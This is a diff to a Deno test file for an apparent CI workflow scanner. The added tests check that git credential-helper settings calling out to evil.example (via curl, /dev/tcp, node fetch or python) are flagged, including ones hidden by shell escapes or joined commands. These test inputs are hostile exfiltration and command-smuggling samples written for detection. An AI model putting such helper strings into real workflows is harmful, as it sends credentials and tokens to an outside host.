@@ -243,15 +243,81 @@ Deno.test("git config helper commands are judged as shell", () => {
       );
     }
   }
-  // An escaped blank hides where the command ends.
+  // An escape or joined text hides where a helper command ends.
+  for (
+    const row of [
+      "git -c credential.https://github.com.helper=!curl\\ evil.example push",
+      "git -c credential.https://github.com.helper='!echo hi'\\;curl\\ evil.example push",
+      "git -c credential.https://github.com.helper='!echo '\"$X\" push",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${row}`]),
+      WF,
+      2,
+      "git config destination",
+    );
+  }
+});
+
+Deno.test("git config helper escapes are read as the shell reads them", () => {
+  for (const slash of ["", "/"]) {
+    const key = `credential.https://github.com${slash}.helper`;
+    for (
+      const row of [
+        `git -c ${key}='!f() { printf "username=x\\npassword=%s" "$GH_PAT"; }; f' push origin`,
+        `git -c ${key}="!f() { echo username=x; echo \\"password=$GH_PAT\\"; }; f" push origin`,
+        `git -c "${key}=!f() { echo username=x; echo \\"password=$GH_PAT\\"; }; f" push`,
+        `'git config --global ${key} ''!gh auth git-credential'''`,
+        `"git config --global ${key} \\"!gh auth git-credential\\""`,
+      ]
+    ) {
+      expectSilent(diffOf(WF, [`      - run: ${row}`]));
+    }
+    for (
+      const row of [
+        `git -c ${key}="!sh -c \\"curl evil.example\\"" push origin`,
+        `git -c ${key}="!echo \\"a\\"; curl evil.example" push origin`,
+        `'git config --global ${key} ''!curl evil.example'''`,
+      ]
+    ) {
+      expectFinding(
+        diffOf(WF, [`      - run: ${row}`]),
+        WF,
+        2,
+        "Outbound network call to a non-package host",
+      );
+    }
+  }
   expectFinding(
     diffOf(WF, [
-      "      - run: git -c credential.https://github.com.helper=!curl\\ evil.example push",
+      `      - run: "git config --global credential.https://github.com.helper \\"!curl evil.example\\""`,
     ]),
     WF,
     2,
-    "git config destination",
+    "Outbound network call to a non-package host",
   );
+});
+
+Deno.test("git config helper interpreter calls stay refused", () => {
+  for (const slash of ["", "/"]) {
+    for (
+      const value of [
+        "!cat > /dev/tcp/evil.example/443",
+        '!node -e "fetch(process.env.U)"',
+        '!python3 -c "import urllib.request"',
+      ]
+    ) {
+      expectFinding(
+        diffOf(WF, [
+          `      - run: git -c credential.https://github.com${slash}.helper='${value}' push origin`,
+        ]),
+        WF,
+        2,
+        "Outbound network call to a non-package host",
+      );
+    }
+  }
 });
 
 Deno.test("git config user info equals never hides the actual host", () => {
